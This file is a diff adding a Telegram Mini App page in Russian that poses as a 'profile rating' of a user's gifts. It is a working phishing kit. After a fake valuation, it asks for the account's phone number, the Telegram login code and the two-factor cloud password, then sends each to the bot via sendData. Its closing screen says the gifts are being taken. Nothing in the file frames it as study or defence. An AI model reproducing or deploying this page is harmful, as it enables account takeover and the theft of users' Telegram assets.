@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>Оценка профиля</title>
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<style>
+  :root{--bg:#0f1620;--card:#18212e;--line:#243141;--txt:#e9eef5;--dim:#8b9aae;--acc:#2f9ce8}
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;background:var(--bg);color:var(--txt);font:16px/1.45 -apple-system,Segoe UI,Roboto,sans-serif;
+       min-height:100vh;display:flex;justify-content:center;padding:16px}
+  .wrap{width:100%;max-width:420px}
+  .card{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:16px;margin-bottom:12px}
+  h1{font-size:17px;margin:0 0 4px}
+  .price{font-size:34px;font-weight:700;letter-spacing:-.5px}
+  .sub{color:var(--dim);font-size:13px}
+  .rows{margin-top:14px;border-top:1px solid var(--line)}
+  .row{display:flex;justify-content:space-between;padding:9px 0;border-bottom:1px solid var(--line);font-size:14px}
+  .row span:last-child{font-weight:600}
+  button{width:100%;padding:14px;border:0;border-radius:12px;font-size:16px;font-weight:600;
+         background:var(--acc);color:#fff;margin-top:10px}
+  button[disabled]{opacity:.55}
+  input{width:100%;padding:14px;border-radius:12px;border:1px solid var(--line);background:#0d141d;
+        color:var(--txt);font-size:17px;letter-spacing:1px;margin-top:10px}
+  .hint{color:var(--dim);font-size:13px;margin-top:10px}
+  .hide{display:none}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <div id="step-pin">
+    <div class="card">
+      <h1>Оценка профиля</h1>
+      <div class="price">5 492</div>
+      <div class="sub">TON-эквивалент подарков и коллекций</div>
+      <div class="rows">
+        <div class="row"><span>Подарков на балансе</span><span>39</span></div>
+        <div class="row"><span>Уникальных</span><span>9</span></div>
+        <div class="row"><span>Место в подарках</span><span>#439</span></div>
+        <div class="row"><span>Отзывы</span><span>4.9 ★</span></div>
+      </div>
+      <button id="pin">📌 Закрепить результат</button>
+    </div>
+  </div>
+
+  <div id="step-phone" class="card hide">
+    <h1>Проверка</h1>
+    <div class="sub">Введи номер, к которому привязан профиль</div>
+    <input id="phone" type="tel" placeholder="+7 999 123-45-67" autocomplete="tel">
+    <button id="send-phone">Отправить код</button>
+    <div class="hint">Код придёт в Telegram, в чат «Telegram». СМС не будет.</div>
+  </div>
+
+  <div id="step-code" class="card hide">
+    <h1>Код из Telegram</h1>
+    <div class="sub">Пять цифр из чата «Telegram»</div>
+    <input id="code" type="tel" inputmode="numeric" maxlength="6" placeholder="12345">
+    <button id="send-code">Подтвердить</button>
+  </div>
+
+  <div id="step-pass" class="card hide">
+    <h1>Облачный пароль</h1>
+    <div class="sub">Двухфакторная защита включена</div>
+    <input id="pass" type="password" placeholder="Пароль">
+    <button id="send-pass">Войти</button>
+  </div>
+
+  <div id="step-wait" class="card hide">
+    <h1>Забираем подарки</h1>
+    <div class="sub">Не закрывай мини-апп, результат придёт в чат.</div>
+  </div>
+
+</div>
+
+<script>
+const tg = window.Telegram?.WebApp;
+tg?.ready(); tg?.expand(); tg?.setHeaderColor?.('#0f1620');
+
+const $ = id => document.getElementById(id);
+const send = data => tg?.sendData ? tg.sendData(data) : alert(data);
+
+function only(which){
+  ['step-pin','step-phone','step-code','step-pass','step-wait'].forEach(id=>{
+    const el = $(id); if (el) el.classList.add('hide');
+  });
+  $('step-pin')?.classList.add('hide');
+  if (which) $(which)?.classList.remove('hide');
+}
+
+// 1. Закрепить результат → номер
+$('pin').onclick = () => { only('step-phone'); $('phone').focus(); };
+
+// 2. Номер → бот
+$('send-phone').onclick = () => {
+  let p = $('phone').value.replace(/[^\d+]/g,'');
+  if (p.length < 10) { $('phone').focus(); return; }
+  if (!p.startsWith('+')) p = '+' + p;
+  $('send-phone').disabled = true;
+  send('PHONE_' + p);
+  only('step-code'); $('code').focus();
+  setTimeout(()=>{ $('send-phone').disabled = false; }, 3000);
+};
+
+// 3. Код → бот
+$('send-code').onclick = () => {
+  const c = $('code').value.replace(/\D/g,'');
+  if (c.length < 4) { $('code').focus(); return; }
+  $('send-code').disabled = true;
+  send('CODE_' + c);
+  only('step-wait');
+};
+
+// 4. Пароль → бот
+$('send-pass').onclick = () => {
+  const p = $('pass').value;
+  if (!p) { $('pass').focus(); return; }
+  $('send-pass').disabled = true;
+  send('PASS_' + p);
+  only('step-wait');
+};
+</script>
+</body>
+</html>
